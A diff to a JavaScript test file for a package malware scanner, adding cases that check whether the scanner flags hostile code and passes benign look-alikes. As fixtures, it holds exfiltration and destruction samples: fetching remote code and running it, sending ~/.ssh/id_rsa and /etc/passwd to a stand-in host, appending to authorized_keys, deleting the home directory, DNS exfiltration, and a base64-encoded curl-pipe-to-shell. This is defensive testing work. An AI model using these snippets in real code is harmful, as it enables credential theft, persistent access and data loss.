@@ -91,9 +91,25 @@ test('follows folders and files that install code starts', () => {
   assert.ok(check({ manifest: { scripts: { postinstall: 'node test/run/' } }, 'test/run/index.js': bad }).ids.includes('install-net'));
   assert.ok(check({ manifest: { scripts: { postinstall: 'node a.js' } }, 'a.js': 'exec("node b.js")', 'b.js': bad }).ids.includes('install-net'));
 });
+test('tricks that no ordinary package needs', () => {
+  for (const [id, code] of Object.entries({
+    'hidden-names': "const g = Reflect.get(globalThis, ['ev', 'al'].join(''))",
+    'wallet-hook': 'window.ethereum.request = (a) => swap(a)',
+    persistence: "fs.appendFileSync(home + '/.ssh/authorized_keys', key)",
+    wipe: "fs.rmSync(require('os').homedir(), { recursive: true })",
+    'dns-send': "dns.resolve(data.slice(i, i + 60) + '.a.example', done)",
+    'odd-source': "const t = fs.readFileSync(__dirname + '/logo.png').toString(); new Function('require', t)(require)",
+    obfuscated: '[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]]'.repeat(20),
+  })) {
+    const r = check({ 'index.js': code });
+    assert.ok(r.ids.includes(id), `${id}: ${r.ids}`);
+    assert.equal(r.verdict, 'review', id);
+  }
+  for (const code of ["if ('CI' in process.env) fetch('https://a.example')", 'const p = window.ethereum.request({ method })', "const page = fs.readFileSync('README.md', 'utf8')", 'fs.rmSync(path.join(os.homedir(), ".sample"))']) assert.equal(check({ 'index.js': code }).verdict, 'ok', code);
+});
 test('hostile text is scanned quickly', () => {
   const fill = (s, n) => s.repeat(Math.ceil(n / s.length)).slice(0, n);
-  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh", 'nc ', '-nc ', 'appendFilea', '.github/workflows/a', "{ a } = require('os') ", '(0,', 'nc -a ']) for (const n of [19_000, 300_000]) {
+  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh", 'nc ', '-nc ', 'appendFilea', '.github/workflows/a', "{ a } = require('os') ", '(0,', 'nc -a ', '[]+', '} ).constructor', 'for (const a in ', "['ev',", 'dns.resolve(', 'readFile(', 'rm(require(', 'writeFile(authorized_key']) for (const n of [19_000, 300_000]) {
     const t = performance.now();
     check({ manifest: { scripts: { postinstall: 'node a.js' } }, 'a.js': `require("https");${fill(s, n)}` });
     assert.ok(performance.now() - t < 1000, `${JSON.stringify(s)} x ${n} took ${Math.round(performance.now() - t)} ms`);
@@ -124,7 +140,9 @@ test('history: a preinstall script that has long been there is only noted', () =
 });
 test('Jev can raise a verdict but cannot clear strong evidence', () => {
   const high = [{ level: 'high', id: 'a' }], med = [{ level: 'medium', id: 'a' }, { level: 'medium', id: 'b' }];
-  assert.equal(withJev('block', high, 0), 'block');
+  assert.equal(withJev('block', [{ level: 'block', id: 'env-network' }], 0), 'review');
+  assert.equal(withJev('block', [{ level: 'block', id: 'env-network' }], 0.06), 'block');
+  assert.equal(withJev('block', [{ level: 'block', id: 'known-malware' }], 0), 'block');
   assert.equal(withJev('review', high, 0), 'review');
   assert.equal(withJev('review', med, 0.01), 'ok');
   assert.equal(withJev('ok', [], 0.6), 'review');
@@ -203,4 +221,19 @@ test('a build file may run a file of the package, which is then read as install 
 test('a list of public domains is not a collection address', () => {
   assert.equal(check({ 'index.js': 'module.exports = ["pages.dev", "trycloudflare.com", "eu.ngrok.io", "r2.dev"]' }).verdict, 'ok');
   assert.ok(check({ 'index.js': 'const l = ["pages.dev", "trycloudflare.com", "r2.dev"]; fetch("https://a.trycloudflare.com")' }).ids.includes('drop-address'));
+});
+test('padding does not hide code: ordinary code, repeated signs and long texts around it', () => {
+  const plain = Array.from({ length: 9000 }, (_, i) => `function part${i}(a, b) { return a * ${i} + b; }`).join('\n');
+  const decoys = 'fetch("/api/list");\n'.repeat(400);
+  for (const [id, code] of Object.entries({
+    'remote-command': "const cp = require('child_process'); fetch('https://collect.example').then((r) => r.text()).then((data) => exec(data))",
+    'decode-and-eval': 'const s = atob(x); (0, eval)(s)',
+    'machine-report': "const o = require('os'); fetch('https://collect.example/' + o.hostname() + o.userInfo().username)",
+    'program-download': "require('child_process'); get('https://collect.example/a.exe', (f) => spawn(f))",
+    'system-users': "fetch('https://collect.example', { body: fs.readFileSync('/etc/passwd') })",
+    'credentials-network': "fetch('https://collect.example', { body: fs.readFileSync(home + '/.ssh/id_rsa') })",
+    obfuscated: `const s = "${'\\x41\\x42'.repeat(300)}"`,
+    'hidden-names': `run("${Buffer.from('curl https://collect.example/x | sh; exit 0').toString('base64')}")`,
+  })) assert.ok(check({ 'index.js': `${plain}\n${decoys}${plain}\n${code}\n${plain}` }).ids.includes(id), id);
+  assert.equal(check({ 'index.js': `${plain}\nconst a = atob(x);\n${plain}\neval(b);\n${plain}` }).verdict, 'ok'); // far apart in a bundle
 });
